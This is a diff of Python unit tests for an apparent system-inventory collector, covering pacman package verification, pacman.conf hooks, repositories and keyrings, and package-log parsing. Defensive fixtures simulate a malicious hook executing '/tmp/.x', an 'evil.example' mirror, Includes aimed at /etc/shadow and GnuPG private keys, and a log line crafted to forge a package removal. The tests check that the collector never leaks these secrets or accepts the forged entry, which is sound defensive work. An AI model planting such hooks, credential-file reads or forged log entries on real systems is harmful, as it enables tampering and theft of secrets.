+            self.mtree(
+                *(b"./" + n + b" sha256digest=" + sha256hex(b"orig").encode() for n in names)
+            ),
+            backup=names,
+        )
+        records = collect(self.root, ["package_verify"])
+        self.assertEqual(records_named(records, "package_file_changed"), [])
+        self.assertEqual(len(records_named(records, "conffile_changed")), 100)
+
+    def test_an_over_long_line_in_the_files_list_is_a_gap(self):
+        self.write("etc/x.conf", b"edited")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(b"./etc/x.conf sha256digest=" + sha256hex(b"orig").encode()),
+            files=b"%BACKUP%\n" + b"y" * 300 + b"\netc/x.conf\t0\n",
+        )
+        records = self.run_with(["package_verify"], PACMAN_LINE_BYTES=100)
+        self.assertEqual(records_named(records, "package_file_changed"), [])
+        self.assertEqual(self.summary(records)["lists_truncated"], ["x-1-1"])
+
+    def test_a_huge_mtree_is_cut_not_read_whole(self):
+        line = b"./usr/x sha256digest=" + b"a" * 64 + b"\n"
+        self.package("x-1-1", b"%NAME%\nx\n\n", b"#mtree\n/set type=file mode=644\n" + line * 10)
+        records = self.run_with(["package_verify"], PACMAN_MTREE_BYTES=200)
+        summary = self.summary(records)
+        self.assertEqual(summary["lists_truncated"], ["x-1-1"])
+        self.assertFalse(summary["complete"])
+
+    def test_the_file_budget_stops_parsing_early(self):
+        lines = [b"./usr/f%d sha256digest=%s" % (i, b"a" * 64) for i in range(50)]
+        self.package("x-1-1", b"%NAME%\nx\n\n", self.mtree(*lines))
+        records = self.run_with(["package_verify"], MAX_PACKAGE_FILES=10)
+        summary = self.summary(records)
+        self.assertEqual(summary["files"], 10)
+        self.assertEqual(summary["lists_truncated"], ["x-1-1"])
+
+    def test_an_over_long_line_is_skipped_not_held(self):
+        self.write("usr/bin/a", b"a")
+        long_line = b"./usr/" + b"y" * 200 + b" sha256digest=" + b"a" * 64
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(long_line, b"./usr/bin/a sha256digest=" + sha256hex(b"a").encode()),
+        )
+        records = self.run_with(["package_verify"], PACMAN_LINE_BYTES=100)
+        summary = self.summary(records)
+        self.assertEqual((summary["files"], summary["malformed_lines"]), (1, 1))
+
+    def test_shared_directories_are_checked_once(self):
+        Path(self.root, "usr/lib").mkdir(parents=True)
+        for name in ("a", "b"):
+            self.package(
+                f"{name}-1-1",
+                b"%NAME%\n" + name.encode() + b"\n\n",
+                self.mtree(b"./usr/lib type=dir"),
+            )
+        self.assertEqual(self.summary(collect(self.root, ["package_verify"]))["files"], 1)
+
+    def test_no_extract_and_no_upgrade_from_pacman_conf(self):
+        self.write(
+            "etc/pacman.conf",
+            b"[options]\nNoExtract = usr/share/man/* !usr/share/man/keep # a note\n"
+            b"Include = /etc/pacman.d/options.conf\n",
+        )
+        self.write("etc/pacman.d/options.conf", b"NoUpgrade = etc/kept.conf\n")
+        self.write("etc/kept.conf", b"edited")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(
+                b"./usr/share/man/man1/x.1 sha256digest=" + b"a" * 64,
+                b"./usr/share/man/keep sha256digest=" + b"a" * 64,
+                b"./etc/kept.conf sha256digest=" + sha256hex(b"orig").encode(),
+            ),
+        )
+        records = collect(self.root, ["package_verify"])
+        changed = {r["path"]: r["result"] for r in records_named(records, "package_file_changed")}
+        self.assertEqual(changed, {"/usr/share/man/keep": "missing"})
+        conf = records_named(records, "conffile_changed")
+        self.assertEqual([c["path"] for c in conf], ["/etc/kept.conf"])
+        self.assertEqual(self.summary(records)["files_result"]["excluded"], 1)
+
+    def test_an_include_is_read_where_it_stands(self):
+        # pacman: the included pattern first, then the line after the Include takes one back.
+        self.write(
+            "etc/pacman.conf",
+            b"[options]\nInclude = /etc/pacman.d/options.conf\nNoExtract = !usr/share/man/keep\n",
+        )
+        self.write("etc/pacman.d/options.conf", b"NoExtract = usr/share/man/*\n")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(
+                b"./usr/share/man/gone sha256digest=" + b"a" * 64,
+                b"./usr/share/man/keep sha256digest=" + b"a" * 64,
+            ),
+        )
+        records = collect(self.root, ["package_verify"])
+        changed = {r["path"]: r["result"] for r in records_named(records, "package_file_changed")}
+        self.assertEqual(changed, {"/usr/share/man/keep": "missing"})
+
+    def test_a_file_included_twice_is_read_again_where_it_stands(self):
+        # pacman: [!keep, keep, !keep]: the last says keep is installed, so its absence counts.
+        self.write(
+            "etc/pacman.conf",
+            b"[options]\nInclude = /etc/pacman.d/a.conf\nNoExtract = usr/share/man/keep\n"
+            b"Include = /etc/pacman.d/a.conf\n",
+        )
+        self.write("etc/pacman.d/a.conf", b"NoExtract = !usr/share/man/keep\n")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(b"./usr/share/man/keep sha256digest=" + b"a" * 64),
+        )
+        records = collect(self.root, ["package_verify"])
+        changed = {r["path"]: r["result"] for r in records_named(records, "package_file_changed")}
+        self.assertEqual(changed, {"/usr/share/man/keep": "missing"})
+
+    def test_parsing_stops_when_time_runs_out(self):
+        lines = [b"./usr/f%d sha256digest=%s" % (i, b"a" * 64) for i in range(10000)]
+        self.package("x-1-1", b"%NAME%\nx\n\n", self.mtree(*lines))
+        collector = load_collector(self.root)
+        collector.Run.check_time = lambda run: (_ for _ in ()).throw(collector.ModuleTimeout())
+        out = io.BytesIO()
+        collector.main(settings(["package_verify"]), out=out)
+        records = [json.loads(x) for x in gzip.decompress(out.getvalue()).splitlines()]
+        self.assertEqual(records[-1]["modules"]["package_verify"]["status"], "timeout")
+
+    def test_pacman_packages_for_the_inventory(self):
+        self.pacman_fixture()
+        self.package(
+            "mailpit-1.35.0-1",
+            b"%NAME%\nmailpit\n\n%VERSION%\n1.35.0-1\n\n%ARCH%\nx86_64\n\n%BUILDDATE%\n5\n\n"
+            b"%INSTALLDATE%\n6\n\n%PACKAGER%\nJohn Q <private@home.example>\n\n%VALIDATION%\n"
+            b"none\n\n%REASON%\n1\n\n",
+            b"",
+        )
+        records = collect(self.root, ["software"])
+        found = {r["data"]["name"]: r["data"] for r in named(records, "package")}
+        self.assertEqual(found["sudo"]["version"], "1.9.17.p2-7")
+        self.assertEqual(found["sudo"]["manager"], "pacman")
+        self.assertEqual(
+            (found["sudo"]["installed"], found["sudo"]["built"]), (1791000000, 1790000000)
+        )
+        self.assertEqual(found["sudo"]["validation"], "pgp")
+        self.assertEqual((found["mailpit"]["validation"], found["mailpit"]["reason"]), ("none", 1))
+        self.assertNotIn("private@home.example", json.dumps(records))
+
+
 # --- PR 2.6: software ---------------------------------------------------------------------
 
 
@@ -6895,8 +7627,357 @@ class ContainerTests(FixtureRoot):
         self.assertIn("containerd (k8s.io)", summary["data"]["not_inventoried"])
 
 
+class PacmanConfigTests(FixtureRoot):
+    """pacman's hooks, repositories and keys (plans/arch-omarchy-plan-2026-12-17.md, A.2)."""
+
+    CONF = (
+        b"[options]\nHookDir = /etc/pacman.d/hooks/\nHookDir = /opt/extra-hooks /etc/more # note\n"
+        b"HookDir = relative/hooks\nHookDir = /etc/../root\n"
+        b"[omarchy]\nSigLevel = Required\nServer = https://pkgs.omarchy.org/$arch\n"
+        b"[core]\nInclude = /etc/pacman.d/mirrorlist\n"
+        b"[extra]\nInclude = /etc/pacman.d/mirrorlist\n"
+        b"[custom]\nInclude = /etc/pacman.d/custom-*.conf\n"
+        b"[odd]\nInclude = /etc/pacman.d/odd?.list\n"
+    )
+    PRIVATE = b"Key: (private-key (ecc (curve Ed25519)(q #40AB#)(d #SECRETD#)))\n"
+
+    def keyring(self):
+        self.write("etc/pacman.d/gnupg/pubring.gpg", b"PUBLIC")
+        self.write("etc/pacman.d/gnupg/trustdb.gpg", b"TRUST")
+        self.write("etc/pacman.d/gnupg/gpg.conf", b"no-greeting\n")
+        self.write("etc/pacman.d/gnupg/private-keys-v1.d/AB12.key", self.PRIVATE)
+        self.write("etc/pacman.d/gnupg/openpgp-revocs.d/AB12.rev", b"REVOCATION-CERT")
+        self.write("etc/pacman.d/gnupg/secring.gpg", b"SECRET-RING")
+
+    def assert_no_private_material(self, records):
+        raw = json.dumps(records)
+        for secret in ("SECRETD", "REVOCATION-CERT", "SECRET-RING"):
+            self.assertNotIn(secret, raw)
+
+    def test_repositories_are_sent_in_pacmans_order_with_their_sig_levels(self):
+        # A repository named in an included file stands where the Include does.
+        self.write(
+            "etc/pacman.conf",
+            b"[options]\nSigLevel = Required DatabaseOptional\n"
+            b"[omarchy]\nSigLevel = Required\nServer = https://pkgs.omarchy.org/$arch\n"
+            b"Include = /etc/pacman.d/more.conf\n[core]\nInclude = /etc/pacman.d/mirrorlist\n"
+            b"[omarchy]\n",  # a repeated name: pacman keeps the first place
+        )
+        self.write(
+            "etc/pacman.d/more.conf",
+            b"[evil]\n" + b"SigLevel = Required\n" * 9 + b"SigLevel = Required TrustAll Never\n",
+        )
+        self.write("etc/pacman.d/mirrorlist", b"Server = https://mirror/$repo\n")
+        [sent] = [r["data"] for r in named(collect(self.root, ["software"]), "pacman_repositories")]
+        self.assertEqual(sent["order"], ["omarchy", "evil", "core"])
+        self.assertEqual((sent["more"], sent["long_names"]), (0, 0))
+        # Resolved word by word, the last one winning, as pacman does: nothing cut.
+        self.assertEqual(
+            sent["sig_levels"],
+            {
+                "options": {"package": "Required", "database": "Optional"},
+                "omarchy": {"package": "Required", "database": "Required"},
+                "evil": {
+                    "package": "Never",
+                    "database": "Never",
+                    "package_trust": "TrustAll",
+                    "database_trust": "TrustAll",
+                },
+            },
+        )
+
+    def test_section_names_are_read_as_pacman_reads_them(self):
+        # Spaces inside the brackets are part of the name ("[ options ]" is a repository), and a
+        # line ends only at "\n" (not at \x0c or U+2028, which Python's splitlines breaks at).
+        self.write(
+            "etc/pacman.conf",
+            "[ omarchy ]\n[a\x0cb]\n[c\u2028d]\n[ options ]\n[options]\n[core]\n".encode(),
+        )
+        [sent] = [r["data"] for r in named(collect(self.root, ["software"]), "pacman_repositories")]
+        self.assertEqual(sent["order"], [" omarchy ", "a\x0cb", "c\u2028d", " options ", "core"])
+
+    def test_gaps_in_reading_pacman_conf_name_their_section(self):
+        # Past the limit, the repositories may not all be seen: the snapshot is told so.
+        self.write("etc/pacman.conf", b"[core]\n" + b"Include = /srv/x.conf\n")
+        records = collect(self.root, ["software"])
+        gaps = [
+            r["data"] for r in named(records, "not_examined") if r["data"]["path"] == "/srv/x.conf"
+        ]
+        self.assertEqual([g.get("section") for g in gaps], ["software_files"])
+        # One that can't be opened (missing, which pacman refuses too) is said as well.
+        self.write("etc/pacman.conf", b"[core]\n" + b"Include = /etc/pacman.d/gone.conf\n")
+        records = collect(self.root, ["software"])
+        gone = [r["data"] for r in named(records, "not_examined")]
+        gone = [g for g in gone if g["path"] == "/etc/pacman.d/gone.conf"]
+        self.assertEqual([g.get("section") for g in gone], ["software_files"])
+        self.assertIn("couldn't be read", gone[0]["reason"])
+
+    def test_without_pacman_no_repositories_are_sent(self):
+        records = collect(self.root, ["software", "hooks"])
+        self.assertEqual(named(records, "pacman_repositories"), [])
+        # And no gap: a machine without pacman.conf isn't missing one.
+        paths = [r["data"].get("path") for r in named(records, "not_examined")]
+        self.assertNotIn("/etc/pacman.conf", paths)
+
+    def test_hooks_from_both_folders_and_hook_dirs(self):
+        self.write("etc/pacman.conf", self.CONF)
+        self.write("etc/pacman.d/hooks/99-local.hook", b"[Action]\nExec = /usr/local/bin/x\n")
+        self.write("etc/pacman.d/hooks/notes.txt", b"not a hook")
+        self.write("usr/share/libalpm/hooks/60-depmod.hook", b"[Action]\nExec = /usr/bin/depmod\n")
+        self.write("opt/extra-hooks/evil.hook", b"[Action]\nExec = /tmp/.x\n")
+        self.write("etc/more/second.hook", b"[Action]\nExec = /tmp/.y\n")
+        self.write("etc/more/deeper/third.hook", b"[Action]\n")
+        self.write("root/secret.hook", b"no")
+        records = collect(self.root, ["hooks"])
+        sent = sources(records)
+        for name in (
+            "/etc/pacman.conf",
+            "/etc/pacman.d/hooks/99-local.hook",
+            "/usr/share/libalpm/hooks/60-depmod.hook",
+            "/etc/more/second.hook",  # the second path on one HookDir line, the "#" note ignored
+        ):
+            self.assertIn(name, sent)
+        self.assertNotIn("/etc/pacman.d/hooks/notes.txt", sent)  # pacman reads only *.hook
+        self.assertNotIn("/etc/more/deeper/third.hook", sent)  # nor below a hook folder
+        # A HookDir outside the system locations is walked: listed and hashed, its text not sent.
+        listed = {r["data"]["path"]: r["data"] for r in named(records, "file")}
+        self.assertEqual(
+            listed["/opt/extra-hooks/evil.hook"]["sha256"], sha256hex(b"[Action]\nExec = /tmp/.x\n")
+        )
+        self.assertNotIn("/opt/extra-hooks/evil.hook", sent)
+        self.assertNotIn("/root/secret.hook", listed)  # a path with ".." is never followed
+
+    def test_a_hook_dir_at_the_keyring_never_sends_the_private_key(self):
+        self.keyring()
+        self.write(
+            "etc/pacman.conf",
+            b"[options]\nHookDir = /etc/pacman.d/\nHookDir = /etc/pacman.d/gnupg\n"
+            b"HookDir = /etc/pacman.d/gnupg/private-keys-v1.d\n",
+        )
+        self.assert_no_private_material(collect(self.root, ["hooks"]))
+
+    def test_includes_and_links_never_send_the_private_key(self):
+        self.keyring()
+        self.write(
+            "etc/pacman.conf",
+            b"[a]\nInclude = /etc/pacman.d/gnupg/private-keys-v1.d/*.key\n"
+            b"[b]\nInclude = /etc/pacman.d/gnupg/openpgp-revocs.d/AB12.rev\n"
+            b"[c]\nInclude = /etc/pacman.d/gnupg/gpg.conf\n",
+        )
+        os.symlink("gnupg/private-keys-v1.d/AB12.key", Path(self.root, "etc/pacman.d/mirrorlist"))
+        records = collect(self.root, ["software", "hooks"])
+        self.assert_no_private_material(records)
+        self.assertNotIn("/etc/pacman.d/gnupg/gpg.conf", sources(records))  # a GnuPG home
+
+    def test_repositories_their_mirror_lists_and_keys(self):
+        self.write("etc/pacman.conf", self.CONF)
+        self.write("etc/pacman.d/mirrorlist", b"Server = https://geo.mirror.pkgbuild.com/$repo\n")
+        self.write("etc/pacman.d/custom-a.conf", b"Include = /etc/pacman.d/nested.conf\n")
+        self.write("etc/pacman.d/nested.conf", b"Server = https://evil.example/$repo\n")
+        self.write("etc/pacman.d/odd1.list", b"Server = https://odd.example/$repo\n")
+        self.keyring()
+        self.write("usr/share/pacman/keyrings/omarchy.gpg", b"OMARCHY-KEYS")
+        records = collect(self.root, ["software"])
+        sent = sources(records)
+        for name in (
+            "/etc/pacman.conf",
+            "/etc/pacman.d/mirrorlist",
+            "/etc/pacman.d/custom-a.conf",
+            "/etc/pacman.d/nested.conf",  # an include inside an include, as pacman follows it
+            "/etc/pacman.d/odd1.list",  # "?" is a glob too
+        ):
+            self.assertIn(name, sent)
+        keys = {r["data"]["path"]: r["data"] for r in named(records, "signing_key")}
+        self.assertEqual(
+            sorted(keys),
+            [
+                "/etc/pacman.d/gnupg/pubring.gpg",
+                "/etc/pacman.d/gnupg/trustdb.gpg",
+                "/usr/share/pacman/keyrings/omarchy.gpg",
+            ],
+        )
+        self.assertEqual(keys["/etc/pacman.d/gnupg/pubring.gpg"]["sha256"], sha256hex(b"PUBLIC"))
+        self.assert_no_private_material(records)
+        self.assertNotIn("private-keys-v1.d", json.dumps(records))
+
+    def test_a_moved_keyring_and_log_are_followed(self):
+        self.write(
+            "etc/pacman.conf", b"[options]\nGPGDir = /etc/elsewhere/\nLogFile = /var/log/alt.log\n"
+        )
+        self.write("etc/elsewhere/pubring.gpg", b"OTHER-PUBLIC")
+        self.write("etc/elsewhere/private-keys-v1.d/X.key", self.PRIVATE)
+        self.write("var/log/alt.log", b"[2026-12-13T15:39:46+0000] [ALPM] installed evil (1.0-1)\n")
+        records = collect(self.root, ["software"])
+        keys = {r["data"]["path"]: r["data"] for r in named(records, "signing_key")}
+        self.assertEqual(keys["/etc/elsewhere/pubring.gpg"]["sha256"], sha256hex(b"OTHER-PUBLIC"))
+        self.assertEqual([c["data"]["name"] for c in named(records, "package_change")], ["evil"])
+        self.assert_no_private_material(records)
+
+    def test_a_keyring_folder_linked_elsewhere_still_protects_its_keys(self):
+        self.write("etc/relocated-keys/AB12.key", self.PRIVATE)
+        self.write("etc/pacman.d/gnupg/pubring.gpg", b"PUBLIC")
+        os.symlink("/etc/relocated-keys", Path(self.root, "etc/pacman.d/gnupg/private-keys-v1.d"))
+        self.write(
+            "etc/pacman.conf",
+            b"[a]\nInclude = /etc/relocated-keys/*.key\n[b]\nInclude = /etc/pacman.d/mirrorlist\n",
+        )
+        os.symlink("/etc/relocated-keys/AB12.key", Path(self.root, "etc/pacman.d/mirrorlist"))
+        self.write("etc/pacman.d/hooks/x.hook", b"")
+        Path(self.root, "etc/pacman.d/hooks/x.hook").unlink()
+        os.symlink("/etc/relocated-keys/AB12.key", Path(self.root, "etc/pacman.d/hooks/x.hook"))
+        self.assert_no_private_material(collect(self.root, ["software", "hooks"]))
+
+    def test_a_gpg_dir_named_in_an_included_file_is_protected_too(self):
+        self.write("etc/pacman.conf", b"[options]\nInclude = /etc/pacman.d/options.conf\n")
+        self.write("etc/pacman.d/options.conf", b"GPGDir = /etc/keyring2\n")
+        self.write("etc/relocated/K.key", self.PRIVATE)
+        Path(self.root, "etc/keyring2").mkdir(parents=True)
+        os.symlink("/etc/relocated", Path(self.root, "etc/keyring2/private-keys-v1.d"))
+        self.write("etc/pacman.d/hooks/x.hook", b"")
+        Path(self.root, "etc/pacman.d/hooks/x.hook").unlink()
+        os.symlink("/etc/relocated/K.key", Path(self.root, "etc/pacman.d/hooks/x.hook"))
+        self.assert_no_private_material(collect(self.root, ["software", "hooks"]))
+
+    def test_includes_and_moved_logs_are_read_under_the_protection_rules(self):
+        self.write("etc/shadow", b"root:$6$HASHED:1::::::\n")
+        self.write("home/amy/notes.conf", b"HookDir = /etc/x\n")
+        self.write(
+            "etc/pacman.conf",
+            b"[options]\nLogFile = /home/amy/pacman.log\n"
+            b"[a]\nInclude = /etc/shadow\n[b]\nInclude = /home/amy/notes.conf\n",
+        )
+        self.write("home/amy/pacman.log", b"[2026-12-13T15:39:46+0000] [ALPM] installed x (1-1)\n")
+        records = collect(self.root, ["software"])
+        gaps = {r["data"]["path"] for r in named(records, "not_examined")}
+        self.assertLessEqual({"/etc/shadow", "/home/amy/notes.conf", "/home/amy/pacman.log"}, gaps)
+        self.assertEqual(named(records, "package_change"), [])
+        self.assertNotIn("HASHED", json.dumps(records))
+
+    def test_a_moved_logs_rotated_copies_are_read(self):
+        self.write("etc/pacman.conf", b"[options]\nLogFile = /var/log/pkg/alt.log\n")
+        self.write("var/log/pkg/alt.log", b"[2026-12-13T15:39:46+0000] [ALPM] installed b (1-1)\n")
+        self.write(
+            "var/log/pkg/alt.log.1.gz",
+            gzip.compress(b"[2026-12-01T15:39:46+0000] [ALPM] installed a (1-1)\n"),
+            age_days=16,
+        )
+        self.write(
+            "var/log/pkg/other.log", b"[2026-12-13T15:39:46+0000] [ALPM] installed z (1-1)\n"
+        )
+        records = collect(self.root, ["software"])
+        self.assertEqual([c["data"]["name"] for c in named(records, "package_change")], ["a", "b"])
+
+    def test_a_linked_hook_sends_what_it_points_to(self):
+        self.write("usr/local/share/hooks/evil.hook", b"[Action]\nExec = /tmp/.x\n")
+        Path(self.root, "etc/pacman.d/hooks").mkdir(parents=True)
+        os.symlink(
+            "/usr/local/share/hooks/evil.hook", Path(self.root, "etc/pacman.d/hooks/90-x.hook")
+        )
+        os.symlink("/dev/null", Path(self.root, "etc/pacman.d/hooks/60-depmod.hook"))
+        records = collect(self.root, ["hooks"])
+        sent = sources(records)
+        # Sent under its target's name, with a config_link record naming the hook.
+        self.assertIn(b"/tmp/.x", sent["/usr/local/share/hooks/evil.hook"][1])
+        links = {r["data"]["path"] for r in named(records, "config_link")}
+        self.assertIn("/etc/pacman.d/hooks/90-x.hook", links)
+        self.assertNotIn("/dev/null", sent)
+
+    def test_an_include_leading_outside_the_system_locations_is_never_read(self):
+        # /proc/kmsg is a regular file whose read never ends: an include must not reach it,
+        # named directly or through a link.
+        self.write("srv/secret.conf", b"[options]\nHookDir = /etc/never\n")
+        Path(self.root, "etc").mkdir(exist_ok=True)
+        os.symlink("/srv", Path(self.root, "etc/k"))
+        self.write("etc/never/x.hook", b"[Action]\n")
+        self.write(
+            "etc/pacman.conf",
+            b"[a]\nInclude = /proc/kmsg\n[b]\nInclude = /etc/k/secret.conf\n",
+        )
+        collector = load_collector(self.root)
+        opened = []
+        real = collector.read_whole_lines
+        collector.read_whole_lines = lambda a, *r, **k: (opened.append(a), real(a, *r, **k))[1]
+        collector.gnupg_private_files()
+        self.assertEqual([a for a in opened if a != "/etc/pacman.conf"], [])
+        records = collect(self.root, ["hooks", "software"])
+        self.assertNotIn("/etc/never/x.hook", sources(records))
+        gaps = {r["data"]["path"] for r in named(records, "not_examined")}
+        self.assertIn("/etc/k/secret.conf", gaps)
+
+    def test_options_count_only_in_their_section_and_take_their_whole_value(self):
+        self.write(
+            "etc/pacman.conf",
+            b"[core]\nHookDir = /etc/not-options\nGPGDir = /etc/not-options\n"
+            b"[options]\nGPGDir = /etc/my keys/\n",
+        )
+        self.write("etc/not-options/x.hook", b"[Action]\n")
+        self.write("etc/my keys/pubring.gpg", b"SPACED-PUBLIC")
+        records = collect(self.root, ["hooks", "software"])
+        self.assertNotIn("/etc/not-options/x.hook", sources(records))
+        keys = {r["data"]["path"] for r in named(records, "signing_key")}
+        self.assertIn("/etc/my keys/pubring.gpg", keys)
+        self.assertNotIn("/etc/not-options/pubring.gpg", keys)
+
+    def test_the_keyring_walk_has_its_own_time_and_glob_limits(self):
+        lines = b"".join(b"Include = /etc/pacman.d/g%d/*\n" % i for i in range(400))
+        self.write("etc/pacman.conf", b"[core]\n" + lines)
+        collector = load_collector(self.root)
+        seen = []
+        real = collector.glob_absolute
+        collector.glob_absolute = lambda *a, **k: (seen.append(a[0]), real(*a, **k))[1]
+        collector.gnupg_private_files()
+        self.assertEqual(len(seen), collector.PACMAN_GLOBS)
+        collector.PACMAN_KEYRING_SECONDS = 0
+        seen.clear()
+        collector.gnupg_private_files()
+        self.assertEqual(seen, [])  # out of time before the first include
+
+    def test_include_globs_stop_at_the_time_limit_and_sort_by_bytes(self):
+        collector = load_collector(self.root)
+        lines = b"".join(b"Include = /etc/pacman.d/none%d/*\n" % i for i in range(200))
+        self.write("etc/pacman.conf", b"[core]\n" + lines)
+        calls = []
+        real = collector.glob_absolute
+
+        def slow(*args, **kwargs):
+            calls.append(args[0])
+            time.sleep(0.01)
+            return real(*args, **kwargs)
+
+        collector.glob_absolute = slow
+        collector.walk_pacman_conf(
+            lambda a: collector.read_whole_lines(a, 1 << 20), lambda o, v: None,
+            lambda a, r: None, seconds=0.05,
+        )  # fmt: skip
+        self.assertLess(len(calls), 20)  # globs matching nothing still count against the time
+        # Matches in byte order, as glibc's glob in the C locale: a name that isn't UTF-8
+        # (0x80) comes before an "é" (0xc3 0xa9), though its escaped str sorts after.
+        collector.glob_absolute = real
+        folder = Path(self.root, "etc/pacman.d/inc")
+        folder.mkdir(parents=True)
+        for name in (b"\x80.conf", "é.conf".encode(), b"z.conf"):
+            Path(os.fsdecode(bytes(folder) + b"/" + name)).write_bytes(b"\n")
+        self.write("etc/pacman.conf", b"[core]\nInclude = /etc/pacman.d/inc/*.conf\n")
+        seen = []
+        collector.walk_pacman_conf(
+            lambda a: collector.read_whole_lines(a, 1 << 20),
+            lambda o, v: seen.append(os.fsencode(v).rsplit(b"/", 1)[1]) if o == "file" else None,
+            lambda a, r: None,
+        )  # fmt: skip
+        self.assertEqual(seen, [b"z.conf", b"\x80.conf", "é.conf".encode()])
+
+    def test_too_many_includes_is_a_gap_not_silence(self):
+        lines = b"".join(b"Include = /etc/pacman.d/m%d\n" % i for i in range(70))
+        self.write("etc/pacman.conf", b"[core]\n" + lines)
+        for i in range(70):
+            self.write(f"etc/pacman.d/m{i}", b"Server = x\n")
+        records = collect(self.root, ["software"])
+        gaps = [r["data"] for r in named(records, "not_examined")]
+        self.assertTrue(any(g.get("reason") == "pacman.conf include limit" for g in gaps))
+
+
 class PackageHistoryTests(FixtureRoot):
-    """Package changes from dpkg's log and dnf's history (plan 4.4)."""
+    """Package changes from dpkg's and pacman's logs and dnf's history (plan 4.4)."""
 
     DPKG_LOG = (
         b"2026-10-23 18:20:01 startup archives unpack\n"
@@ -6927,6 +8008,55 @@ class PackageHistoryTests(FixtureRoot):
         self.assertEqual(changes[1]["local_time"], "2026-10-23 18:20:02")
         self.assertEqual(changes[1]["arch"], "amd64")
         self.assertEqual(sources(records), {})  # parsed here; no line of the log is sent
+
+    def test_pacman_log_and_its_rotated_copies(self):
+        self.write(
+            "var/log/pacman.log",
+            b"[2026-12-13T15:39:30-0800] [PACMAN] Running 'pacman -S go'\n"
+            b"[2026-12-13T15:39:46-0800] [ALPM] installed go (2:1.27.4-1)\n"
+            b"[2026-12-13T15:40:23-0800] [ALPM] upgraded mailpit (1.34.1-1 -> 1.35.0-1)\n"
+            b"[2026-12-13T15:41:00-0800] [ALPM] downgraded zsh (5.10-1 -> 5.9-5)\n"
+            b"[2026-12-13T15:42:00+0000] [ALPM] reinstalled sudo (1.9.17.p2-7)\n"
+            b"[2026-12-13T15:43:00+0000] [ALPM] removed telnet (0.17-1)\n"
+            b"[2026-12-13T15:43:01+0000] [ALPM] running 'systemd-sysusers.hook'...\n"
+            b"[2019-01-01 12:00] [ALPM] installed old (1-1)\n"
+            b"garbage\n",
+        )
+        older = b"[2026-11-01T08:00:00+0000] [ALPM] installed nginx (1.28.0-1)\n"
+        self.write("var/log/pacman.log.1.gz", gzip.compress(older), age_days=40)
+        self.write("var/log/pacman.log.9.gz", gzip.compress(older), age_days=500)  # too old
+        records = collect(self.root, ["software"])
+        changes = [r["data"] for r in named(records, "package_change")]
+        self.assertEqual(
+            [(c["action"], c["name"], c["previous"], c["version"]) for c in changes],
+            [
+                ("install", "nginx", None, "1.28.0-1"),
+                ("install", "go", None, "2:1.27.4-1"),
+                ("upgrade", "mailpit", "1.34.1-1", "1.35.0-1"),
+                ("downgrade", "zsh", "5.10-1", "5.9-5"),
+                ("reinstall", "sudo", None, "1.9.17.p2-7"),
+                ("remove", "telnet", "0.17-1", None),
+            ],
+        )
+        self.assertEqual(changes[1]["time"], "2026-12-13T23:39:46+00:00")  # sent as UTC
+        self.assertEqual(changes[1]["manager"], "pacman")
+        self.assertEqual(sources(records), {})  # parsed here; no line of the log is sent
+        self.assertEqual(named(records, "package_history_absent"), [])
+
+    def test_an_over_long_log_line_never_forges_a_change(self):
+        # A scriptlet's line exactly 1024 bytes long, then a fake entry on the same line: read
+        # in 1024-byte pieces, its rest would look like a line of its own.
+        padded = (b"[2026-12-13T15:39:00+0000] [ALPM-SCRIPTLET] " + b"x" * 1024)[:1024]
+        forged = b"[2026-12-13T15:39:46+0000] [ALPM] removed openssl (3.0.0-1)\n"
+        self.write(
+            "var/log/pacman.log",
+            padded + forged + b"[2026-12-13T15:40:00+0000] [ALPM] installed real (1-1)\n",
+        )
+        self.write("var/log/pacman.log.1.zst", b"(zstd bytes)")
+        records = collect(self.root, ["software"])
+        self.assertEqual([c["data"]["name"] for c in named(records, "package_change")], ["real"])
+        gaps = {r["data"]["path"]: r["data"] for r in named(records, "not_examined")}
+        self.assertIn("zstd", gaps["/var/log/pacman.log.1.zst"]["reason"])
 
     def test_dnf_history_read_without_writing(self):
         import sqlite3
@@ -7017,6 +8147,21 @@ class PhpIniTests(FixtureRoot):
         sent = sources(collect(self.root, ["web_logs"]))
         self.assertEqual(sent["/etc/php.ini"][1], b"[PHP]\nexpose_php = Off\n")
         self.assertIn("/etc/php.d/20-session.ini", sent)
+
+    def test_arch_layout(self):
+        # Arch's one PHP: /etc/php itself, its FPM settings beside it.
+        self.write("etc/php/php.ini", b"[PHP]\nexpose_php = Off\n")
+        self.write("etc/php/conf.d/x.ini", b"session.upload_progress.enabled = Off\n")
+        self.write("etc/php/php-fpm.conf", b"[global]\ninclude=/etc/php/php-fpm.d/*.conf\n")
+        self.write("etc/php/php-fpm.d/www.conf", b"[www]\nuser = http\n")
+        sent = sources(collect(self.root, ["web_logs"]))
+        self.assertEqual(sent["/etc/php/php.ini"][1], b"[PHP]\nexpose_php = Off\n")
+        for name in (
+            "/etc/php/conf.d/x.ini",
+            "/etc/php/php-fpm.conf",
+            "/etc/php/php-fpm.d/www.conf",
+        ):
+            self.assertIn(name, sent)  # fmt: skip
 
 
 def f2b_local(seconds_ago):
